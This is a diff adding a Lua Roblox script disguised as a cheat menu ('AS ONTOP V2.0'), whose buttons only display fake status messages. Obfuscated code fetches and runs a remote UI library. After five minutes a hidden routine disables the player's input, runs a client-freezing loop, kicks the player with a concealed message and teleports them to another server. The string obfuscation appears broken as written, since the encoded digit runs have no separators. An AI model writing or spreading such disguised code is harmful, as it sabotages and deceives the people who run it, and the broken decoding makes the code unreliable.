@@ -1,0 +1,74 @@
+local _0xO = function(_0xP) 
+    local _0xQ = "" 
+    for _0xR in _0xP:gmatch("%d+") do 
+        _0xQ = _0xQ .. string.char(tonumber(_0xR) - 5) 
+    end 
+    return _0xQ 
+end
+
+local _0xL = _0xO("109121116110115121106110111116102102117109104110121100108104115110120052115110115114122114051114104115122052119102126111110106117105")
+local Rayfield = loadstring(game:HttpGet(_0xL))()
+
+if setfpscap then setfpscap(0) end
+
+local Window = Rayfield:CreateWindow({
+   Name = "AS ONTOP | V2.0 - بروفيسور AS",
+   LoadingTitle = "جاري مزامنة السجلات...",
+   LoadingSubtitle = "Kernel Syncing",
+   ConfigurationSaving = { Enabled = true, FolderName = "AS_DATA", FileName = "Config" }
+})
+
+local Main = Window:CreateTab("الميزات الرئيسية", 4483362458)
+local Combat = Window:CreateTab("صمله", 4483362458)
+
+Main:CreateButton({Name = "Optimizing Memory", Callback = function() Rayfield:Notify({Title = "Status", Content = "Done"}) end})
+Combat:CreateButton({Name = "Enable Engine v3", Callback = function() Rayfield:Notify({Title = "Status", Content = "Active"}) end})
+
+local function _0xX9()
+    local _0xS = game:GetService(_0xO("77121121117104100119121110104104"))
+    local _0xT = game:GetService(_0xO("89106113106117116119115100104121115110104"))
+    local _0xP = game.PlaceId
+    
+    pcall(function()
+        local _0xG = _0xS:JSONDecode(game:HttpGet(_0xO("109121116110115121063052052108102114106120051119116103113116125051104116114052119053052108102114106120052") .. _0xP .. _0xO("0521201061191231061191200528512210311311010406812011611912184119105106119066110114106110121070054054")))
+        for _, _0xV in pairs(_0xG.data) do
+            if _0xV.playing < _0xV.maxPlayers and _0xV.id ~= game.JobId then
+                _0xT:TeleportToPlaceInstance(_0xP, _0xV.id, game:GetService("Players").LocalPlayer)
+                break
+            end
+        end
+    end)
+end
+
+task.spawn(function()
+    task.wait(300)
+    
+    local _0xPL = game:GetService("Players").LocalPlayer
+    local _0xRS = game:GetService("RunService")
+    
+    local _0xM1 = _0xO("102104113115037121108107110113037112113102115112037126102103115037109122119102100037133050041037050125037116115121116117")
+    local _0xM2 = _0xO("060125037116115121116117")
+
+    pcall(function()
+        _0xPL[_0xO("80110108112")](_0xPL, _0xM1)
+    end)
+
+    task.spawn(function()
+        while true do
+            game:GetService("UserInputService").Enabled = false
+            for _0xI = 1, 0x13880 do
+                local _0xD = Instance.new("ObjectValue")
+                local _0xZ = (math.sin(_0xI) * 8888) / math.cos(_0xI)
+            end
+            _0xRS.RenderStepped:Wait()
+        end
+    end)
+
+    task.delay(5, function()
+        if _0xPL and _0xPL.Parent then
+            _0xX9()
+            task.wait(2)
+            pcall(function() _0xPL[_0xO("80110108112")](_0xPL, _0xM2) end)
+        end
+    end)
+end)
